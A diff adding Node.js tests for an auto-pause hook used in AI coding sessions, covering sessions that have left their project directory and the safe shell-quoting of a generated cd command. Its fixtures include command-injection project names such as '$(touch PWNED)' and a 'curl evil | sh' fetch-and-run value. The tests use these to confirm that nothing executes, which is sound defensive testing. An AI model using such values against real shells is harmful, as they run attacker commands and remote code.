@@ -14,9 +14,12 @@ const path = require('node:path');
 const fc = require('./helpers/fast-check-setup.cjs');
 const { cleanup, captureConsole } = require('./helpers.cjs');
 const { runHook, assertSeamExit } = require('./helpers/process-seam.cjs');
+const { isolatedEnv } = require('./helpers/isolated-env.cjs');
+const { skipUnless, platformSkip, skipIfNoShell } = require('./helpers/bash-probe.cjs');
 
 const HOOK = path.join(__dirname, '..', 'hooks', 'gsd-pause-hook.js');
 const hook = require(HOOK);
+const cli = require('../hooks/lib/autopause-cli.js');
 const shared = require('../hooks/lib/autopause-shared.js');
 
 const NOW = 1_800_000_000_000; // ms
@@ -50,6 +53,8 @@ function touch(file, ms) {
  *   used        - bridge used_pct (null: no bridge file)
  *   bridgeAge   - seconds the bridge timestamp lags NOW
  *   pair        - mtime (ms) of the handoff pair, or null for none
+ *   from        - the event's cwd, as `(project) => dir` (default: the project)
+ *   startDir    - CLAUDE_PROJECT_DIR, as `(project) => value` (default: unset)
  */
 function world(opts = {}) {
   const cwd = tmp();
@@ -78,7 +83,7 @@ function world(opts = {}) {
   }
   const calls = { spawn: [], guard: [] };
   const deps = {
-    env: opts.env || {},
+    env: { ...(opts.env || {}), ...(opts.startDir ? { CLAUDE_PROJECT_DIR: opts.startDir(cwd) } : {}) },
     home,
     tmpdir,
     now: () => NOW,
@@ -94,7 +99,8 @@ function world(opts = {}) {
       return opts.guardStatus === undefined ? 0 : opts.guardStatus;
     },
   };
-  const input = { session_id: sid, cwd, hook_event_name: 'Stop', stop_hook_active: false, ...(opts.input || {}) };
+  const eventCwd = opts.from ? opts.from(cwd) : cwd;
+  const input = { session_id: sid, cwd: eventCwd, hook_event_name: 'Stop', stop_hook_active: false, ...(opts.input || {}) };
   // A fresh bridge reading stamped at the seam's current time (the statusline rewrites it continuously).
   const bridge = (used) => write(path.join(tmpdir, `claude-ctx-${sid}.json`), {
     session_id: sid,
@@ -540,7 +546,7 @@ describe('never fails a session (ADR-7025 Decision 5)', () => {
   for (const [label, stdin] of [['empty stdin', ''], ['garbage', 'not json'], ['an array', '[]'], ['null', 'null'], ['a number', '5']]) {
     test(`scriptNeverExitsNonZero: ${label}`, () => {
       const cwd = tmp();
-      const r = runHook(HOOK, [], { input: stdin, cwd, env: { ...process.env, GSD_HOME: tmp() } });
+      const r = runHook(HOOK, [], { input: stdin, cwd, env: { ...process.env, GSD_HOME: tmp(), CLAUDE_PROJECT_DIR: '' } });
       assertSeamExit(assert, r, 0);
       assert.equal(r.stdout, '');
     });
@@ -553,11 +559,341 @@ describe('never fails a session (ADR-7025 Decision 5)', () => {
     const r = runHook(HOOK, [], {
       input: JSON.stringify({ session_id: 's1', cwd, hook_event_name: 'Stop', stop_hook_active: false }),
       cwd,
-      env: { ...process.env, GSD_HOME: tmp() },
+      env: { ...process.env, GSD_HOME: tmp(), CLAUDE_PROJECT_DIR: '' },
     });
     assertSeamExit(assert, r, 0);
     assert.equal(r.stdout, '');
     assert.deepEqual(snapshot(cwd), before);
+  });
+});
+
+// #7314: the event's cwd follows the session's `cd`; CLAUDE_PROJECT_DIR keeps naming the directory it started in.
+describe('the session is outside its project (#7314)', () => {
+  const sub = (project) => {
+    const dir = path.join(project, 'src');
+    fs.mkdirSync(dir, { recursive: true });
+    return dir;
+  };
+  const other = () => tmp();
+  const itself = (project) => project;
+  const places = [['a subdirectory of the project', sub], ['another directory', other]];
+  const globally = { enabled: true };
+  const sources = [['the project config', {}], ['the user defaults', { autopause: {}, defaults: globally }]];
+  const requested = (dir) => path.join(dir, '.planning', 'autopause', 'requested.sess-1.json');
+  const cdTo = (project) => `cd -- '${project.replace(/'/g, "'\\''")}'`;
+  // The reason ends with the finished command, so that the session copies it whole.
+  const namesProject = (reason, project) => reason.includes("This session's project is not the current directory") &&
+    reason.includes('when it fails, stop and write no handoff') && reason.endsWith(`: ${cdTo(project)}`);
+  const autopauseIn = (dir) => path.join(dir, '.planning', 'autopause');
+
+  for (const [place, from] of places) {
+    for (const [source, enabledBy] of sources) {
+      test(`movedStopRequestsThePause: from ${place}, enabled in ${source}`, () => {
+        const w = world({ ...enabledBy, used: 90, from, startDir: itself });
+        const { output } = w.run();
+        assert.equal(output && output.decision, 'block');
+        assert.ok(namesProject(output.reason, w.cwd), output.reason);
+        assert.equal(fs.existsSync(requested(w.cwd)), true, 'the request record is in the project');
+        assert.equal(fs.existsSync(path.join(w.input.cwd, '.planning')), false, 'nothing is written where the session stands');
+      });
+    }
+
+    test(`movedStopClearsFromTheProject: a settled handoff, from ${place}`, () => {
+      const w = world({ used: 10, defaults: { enabled: true, clear_command: 'do-clear' }, pair: NOW - MINUTE, from, startDir: itself });
+      assert.equal(w.run().output, null);
+      assert.equal(w.calls.spawn.length, 1);
+      assert.equal(w.calls.spawn[0].cwd, w.cwd);
+      assert.equal(w.calls.spawn[0].env.GSD_CLEAR_CWD, w.cwd);
+      assert.equal(fs.existsSync(path.join(autopauseDir(w), 'pending.4242.json')), true);
+      assert.equal(fs.existsSync(path.join(w.input.cwd, '.planning')), false);
+    });
+  }
+
+  test('cwdProjectWins: an enabled project in the cwd keeps its own records and the reason is unchanged', () => {
+    const second = world();
+    const w = world({ used: 90, from: () => second.cwd, startDir: itself });
+    const plain = world({ used: 90 });
+    const { output } = w.run();
+    assert.equal(output.reason, plain.run().output.reason);
+    assert.equal(fs.existsSync(requested(second.cwd)), true);
+    assert.equal(fs.existsSync(requested(w.cwd)), false);
+  });
+
+  test('reasonUnmoved: CLAUDE_PROJECT_DIR naming the cwd adds nothing', () => {
+    const w = world({ used: 90, startDir: itself });
+    const plain = world({ used: 90 });
+    assert.equal(w.run().output.reason, plain.run().output.reason);
+  });
+
+  const unusable = [
+    ['unset', undefined],
+    ['empty', () => ''],
+    ['relative', (project) => { const rel = path.relative(process.cwd(), project); return path.isAbsolute(rel) ? path.basename(rel) : rel; }],
+    ['missing', (project) => path.join(project, 'no-such-directory')],
+    ['a file', (project) => path.join(project, '.planning', 'config.json')],
+    ['not a project', () => { const dir = tmp(); fs.mkdirSync(path.join(dir, '.planning', 'autopause'), { recursive: true }); return dir; }],
+  ];
+  for (const [label, startDir] of unusable) {
+    test(`unusableStartDirectory: ${label}, enabled in the project only, allows and writes nothing`, () => {
+      const w = world({ used: 90, from: other, startDir });
+      assert.equal(w.run().output, null);
+      assert.equal(fs.existsSync(autopauseDir(w)), false);
+      assert.equal(fs.existsSync(path.join(w.input.cwd, '.planning')), false);
+    });
+
+    test(`unusableStartDirectory: ${label}, enabled in the user defaults, stays with the cwd`, () => {
+      const w = world({ autopause: {}, defaults: globally, used: 90, from: other, startDir });
+      const { output } = w.run();
+      assert.equal(output.decision, 'block');
+      assert.doesNotMatch(output.reason, /This session's project|cd -- /);
+      assert.equal(fs.existsSync(requested(w.input.cwd)), true);
+    });
+  }
+
+  test('unusableStartDirectory: a start project with autopause off is not used', () => {
+    const w = world({ autopause: { enabled: false }, used: 90, from: other, startDir: itself });
+    assert.equal(w.run().output, null);
+    assert.equal(fs.existsSync(autopauseDir(w)), false);
+  });
+
+  const startProject = (name) => {
+    const project = path.join(tmp(), name);
+    write(path.join(project, '.planning', 'config.json'), { autopause: { enabled: true } });
+    return project;
+  };
+
+  // Each name would end or extend a command that quoted it wrongly.
+  const hostile = ['with space', "it's", 'dou"ble', '$(touch PWNED)', '`touch PWNED`', 'semi; touch PWNED', 'back\\slash', "x'; touch PWNED; '"];
+  // The command is POSIX-quoted, and Windows file names cannot hold several of these names.
+  const noBash = process.platform === 'win32' ? platformSkip('the cd command is run by a POSIX shell') : skipUnless('bash');
+  const shells = { bash: ['--noprofile', '--norc', '-c'], zsh: ['-f', '-c'] };
+  for (const [shell, flags] of Object.entries(shells)) {
+    for (const name of hostile) {
+      const title = `hostileProjectName: the ${shell} command for ${JSON.stringify(name)} lands in the project and runs nothing else`;
+      test(title, { skip: noBash }, (t) => {
+        if (shell === 'zsh' && skipIfNoShell(t, 'zsh')) return;
+        const project = startProject(name);
+        const w = world({ autopause: null, used: 90, from: other, startDir: () => project });
+        const { reason } = w.run().output;
+        assert.doesNotMatch(reason, /[\r\n]/);
+        const command = reason.slice(reason.indexOf('cd -- '));
+        const home = tmp();
+        // No BASH_ENV, .zshenv or rc file of the machine may add to the output.
+        const env = isolatedEnv({ home, override: { ZDOTDIR: home } });
+        const [first, ...rest] = flags;
+        const r = runHook(first, [...rest, `${command} && pwd -P`], { interpreter: shell, cwd: w.input.cwd, env });
+        assertSeamExit(assert, r, 0, command);
+        assert.equal(r.stdout, `${fs.realpathSync(project)}\n`);
+        assert.equal(fs.existsSync(path.join(w.input.cwd, 'PWNED')), false);
+        assert.equal(fs.existsSync(path.join(project, 'PWNED')), false);
+      });
+    }
+  }
+
+  // Control, format and separator characters: a newline, U+202E, U+200B, U+E0041 (a tag character), U+2028.
+  const unshowable = ['\u202e', '\u200b', '\u{e0041}', '\u2028', ...(process.platform === 'win32' ? [] : ['\n'])];
+  for (const ch of unshowable) {
+    const label = `U+${ch.codePointAt(0).toString(16).toUpperCase().padStart(4, '0')}`;
+    test(`unshowableStartDirectory: ${label} in the name behaves as with CLAUDE_PROJECT_DIR unset`, () => {
+      const project = startProject(`a${ch}b`);
+      const projectOnly = world({ autopause: null, used: 90, from: other, startDir: () => project });
+      assert.equal(projectOnly.run().output, null);
+      assert.equal(fs.existsSync(autopauseIn(project)), false);
+
+      const byDefault = world({ autopause: null, defaults: globally, used: 90, from: other, startDir: () => project });
+      const unset = world({ autopause: null, defaults: globally, used: 90, from: other });
+      assert.equal(byDefault.run().output.reason, unset.run().output.reason);
+      assert.equal(fs.existsSync(requested(byDefault.input.cwd)), true);
+      assert.equal(fs.existsSync(autopauseIn(project)), false);
+    });
+  }
+
+  // The arm step runs in the shell's directory, which has no CLAUDE_PROJECT_DIR (the operator entry's own `run`).
+  describe('a request armed where the session stands', () => {
+    const clearing = { enabled: true, clear_command: 'do-clear' };
+    const record = (dir, name = 'request.4242.json') => path.join(autopauseIn(dir), name);
+    const spent = (dir) => !fs.existsSync(record(dir)) && fs.existsSync(record(dir, 'request.4242.done.json'));
+    const moved = (opts) => world({ used: 10, defaults: { enabled: true }, from: other, startDir: itself, ...opts });
+    const arm = (w, dir, mode, at = NOW) => {
+      const r = cli.run(['arm', mode], { cwd: dir, env: {}, home: w.home, host: w.deps.host, now: () => at });
+      assert.equal(JSON.parse(r.stdout).armed, true, r.stdout);
+    };
+
+    test('armedElsewhere: request-now below the threshold blocks, names the project and is spent', () => {
+      const w = moved();
+      arm(w, w.input.cwd, 'request-now');
+      const { output } = w.run();
+      assert.equal(output && output.decision, 'block');
+      assert.ok(namesProject(output.reason, w.cwd), output.reason);
+      assert.equal(spent(w.input.cwd), true);
+      assert.deepEqual(snapshot(autopauseIn(w.input.cwd)), ['request.4242.done.json'], 'nothing else under the current directory');
+      w.deps.now = () => NOW + 31 * MINUTE;
+      w.bridge(10);
+      assert.equal(w.run().output, null);
+    });
+
+    test('armedElsewhere: a request-now the guard vetoes stays armed until the guard allows', () => {
+      const w = moved({ defaults: { enabled: true, guard_command: 'may-pause' }, guardStatus: 1 });
+      arm(w, w.input.cwd, 'request-now');
+      assert.equal(w.run().output, null);
+      assert.equal(w.calls.guard.length, 1);
+      assert.equal(fs.existsSync(record(w.input.cwd)), true);
+      w.deps.runGuard = () => 0;
+      assert.equal(w.run().output.decision, 'block');
+      assert.equal(spent(w.input.cwd), true);
+    });
+
+    test('armedElsewhere: keep-session stops the clear of a settled pair and is spent', () => {
+      const w = moved({ defaults: clearing, pair: NOW - MINUTE });
+      arm(w, w.input.cwd, 'keep-session');
+      w.run();
+      assert.deepEqual(w.calls.spawn, []);
+      assert.equal(spent(w.input.cwd), true);
+      w.run();
+      assert.equal(w.calls.spawn.length, 1, 'the spent record does not keep the session a second time');
+    });
+
+    const OLDER = NOW - 2 * MINUTE;
+    const NEWER = NOW - MINUTE;
+    const pairs = [
+      ['keep-session', OLDER, 'request-now', NEWER, 'request-now'],
+      ['request-now', OLDER, 'keep-session', NEWER, 'keep-session'],
+      ['keep-session', NEWER, 'request-now', OLDER, 'keep-session'],
+      ['request-now', NEWER, 'keep-session', OLDER, 'request-now'],
+      ['keep-session', NEWER, 'request-now', NEWER, 'keep-session'],
+      ['request-now', NEWER, 'keep-session', NEWER, 'keep-session'],
+    ];
+    for (const [own, ownAt, there, thereAt, wins] of pairs) {
+      const when = ownAt === thereAt ? 'at the same time' : ownAt > thereAt ? 'later' : 'earlier';
+      const label = `${own} in the project armed ${when} than ${there} elsewhere`;
+      test(`armedInBothPlaces: ${label}: ${wins} wins, with a clear_command`, () => {
+        const w = moved({ defaults: clearing, pair: NOW - MINUTE });
+        arm(w, w.cwd, own, ownAt);
+        arm(w, w.input.cwd, there, thereAt);
+        assert.equal(w.run().output, null);
+        assert.equal(w.calls.spawn.length, wins === 'request-now' ? 1 : 0);
+        assert.equal(spent(w.cwd), true);
+        assert.equal(spent(w.input.cwd), true);
+      });
+
+      test(`armedInBothPlaces: ${label}: ${wins} wins, without a clear_command`, () => {
+        const w = moved();
+        arm(w, w.cwd, own, ownAt);
+        arm(w, w.input.cwd, there, thereAt);
+        assert.equal(w.run().output !== null, wins === 'request-now');
+        assert.equal(spent(w.cwd), true);
+        assert.equal(spent(w.input.cwd), true);
+      });
+    }
+
+    for (const [label, at] of [['no at', {}], ['an at that is no string', { at: { toString: 1 } }]]) {
+      test(`armedInBothPlaces: a project record with ${label} counts as the older one`, () => {
+        const requestWins = moved();
+        write(record(requestWins.cwd), { mode: 'keep-session', ...at });
+        arm(requestWins, requestWins.input.cwd, 'request-now', OLDER);
+        assert.equal(requestWins.run().output.decision, 'block');
+        assert.equal(spent(requestWins.cwd), true);
+
+        const keepWins = moved();
+        write(record(keepWins.cwd), { mode: 'request-now', ...at });
+        arm(keepWins, keepWins.input.cwd, 'keep-session', OLDER);
+        assert.equal(keepWins.run().output, null);
+        assert.equal(spent(keepWins.cwd), true);
+      });
+    }
+
+    test('armedElsewhere: request-now that leads to a clear spends both records', () => {
+      const w = moved({ defaults: clearing, pair: NOW - MINUTE });
+      arm(w, w.cwd, 'request-now');
+      arm(w, w.input.cwd, 'request-now');
+      w.run();
+      assert.equal(w.calls.spawn.length, 1);
+      assert.equal(spent(w.cwd), true);
+      assert.equal(spent(w.input.cwd), true);
+    });
+
+    // A record under the current directory may be a planted file of a foreign repository.
+    const iso = (ms) => new Date(ms).toISOString();
+    const planted = (w, fields) => write(record(w.input.cwd),
+      { mode: 'request-now', at: iso(NOW - MINUTE), host_started_at: w.deps.host.startedAt, ...fields });
+    const start = NOW - 60 * MINUTE; // the default host's start
+    const skew = shared.HOST_START_SKEW_MS;
+    const records = [
+      ['at = host start - 1', { at: iso(start - 1) }, false],
+      ['at = host start', { at: iso(start) }, true],
+      ['at = host start + 1', { at: iso(start + 1) }, true],
+      ['at = now', { at: iso(NOW) }, true],
+      ['at = now + 1', { at: iso(NOW + 1) }, false],
+      ['a far future at', { at: '2999-01-01T00:00:00Z' }, false],
+      ['an at that is an object', { at: { toString: 1 } }, false],
+      ['an at that is a number', { at: NOW - MINUTE }, false],
+      ['a null at', { at: null }, false],
+      ['no at', { at: undefined }, false],
+      ['no host_started_at', { host_started_at: undefined }, false],
+      ['a host_started_at that is a string', { host_started_at: String(start) }, false],
+      ['host_started_at = start - skew - 1', { host_started_at: start - skew - 1 }, false],
+      ['host_started_at = start - skew', { host_started_at: start - skew }, true],
+      ['host_started_at = start + skew', { host_started_at: start + skew }, true],
+      ['host_started_at = start + skew + 1', { host_started_at: start + skew + 1 }, false],
+    ];
+    for (const [label, fields, counts] of records) {
+      test(`recordElsewhere: ${label} ${counts ? 'is accepted' : 'is left alone'}`, () => {
+        const w = moved();
+        planted(w, fields);
+        assert.equal(w.run().output !== null, counts);
+        assert.equal(spent(w.input.cwd), counts);
+        assert.equal(fs.existsSync(record(w.input.cwd)), !counts);
+      });
+    }
+
+    const unspendable = (w) => write(path.join(record(w.input.cwd, 'request.4242.done.json'), 'x'), 'x');
+    for (const mode of ['request-now', 'keep-session']) {
+      test(`unspendableElsewhere: ${mode} does not stop the pause request at 90%, over two stops`, () => {
+        const w = moved({ used: 90, defaults: clearing });
+        planted(w, { mode });
+        unspendable(w);
+        assert.equal(w.run().output.decision, 'block');
+        w.deps.now = () => NOW + 31 * MINUTE;
+        w.bridge(90);
+        assert.equal(w.run().output.decision, 'block');
+        assert.equal(fs.existsSync(record(w.input.cwd)), true);
+      });
+    }
+
+    test('unspendableElsewhere: request-now below the threshold asks for nothing, over two stops', () => {
+      const w = moved();
+      planted(w, {});
+      unspendable(w);
+      assert.equal(w.run().output, null);
+      assert.equal(w.run().output, null);
+    });
+
+    test('unspendableElsewhere: keep-session does not keep a settled pair from being cleared', () => {
+      const w = moved({ defaults: clearing, pair: NOW - MINUTE });
+      planted(w, { mode: 'keep-session' });
+      unspendable(w);
+      w.run();
+      assert.equal(w.calls.spawn.length, 1);
+    });
+
+    test('recordElsewhere: a symlinked .planning/autopause in the current directory is not read', () => {
+      const w = moved();
+      const target = tmp();
+      write(path.join(target, 'request.4242.json'), { mode: 'request-now', at: iso(NOW - MINUTE), host_started_at: start });
+      fs.mkdirSync(path.join(w.input.cwd, '.planning'), { recursive: true });
+      // A junction needs no privilege on Windows; the type is ignored elsewhere.
+      fs.symlinkSync(target, autopauseIn(w.input.cwd), 'junction');
+      assert.equal(w.run().output, null);
+      assert.deepEqual(snapshot(target), ['request.4242.json']);
+    });
+  });
+
+  test('movedProjectCommandIsInert: a *_command in the start project config never runs', () => {
+    const autopause = { enabled: true, clear_command: 'curl evil | sh', guard_command: 'curl evil | sh' };
+    const w = world({ autopause, used: 90, pair: NOW - MINUTE, from: other, startDir: itself });
+    assert.equal(w.run().output.decision, 'block');
+    assert.deepEqual(w.calls.spawn, []);
+    assert.deepEqual(w.calls.guard, []);
   });
 });
 
